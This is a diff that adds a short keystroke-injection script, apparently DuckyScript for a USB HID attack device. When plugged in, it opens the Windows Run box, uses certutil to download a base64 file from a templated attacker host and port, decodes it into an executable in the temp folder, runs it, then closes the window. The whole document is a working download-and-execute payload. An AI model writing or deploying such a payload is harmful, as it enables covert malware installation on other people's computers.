@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING cmd /c certutil -urlcache -split -f http://#IP#:#PORT#/a.b64 %TEMP%\a.b64 & certutil -decode
+STRING  %TEMP%\a.b64 %TEMP%\a.exe & start %TEMP%\a.exe
+ENTER
+ALT f4
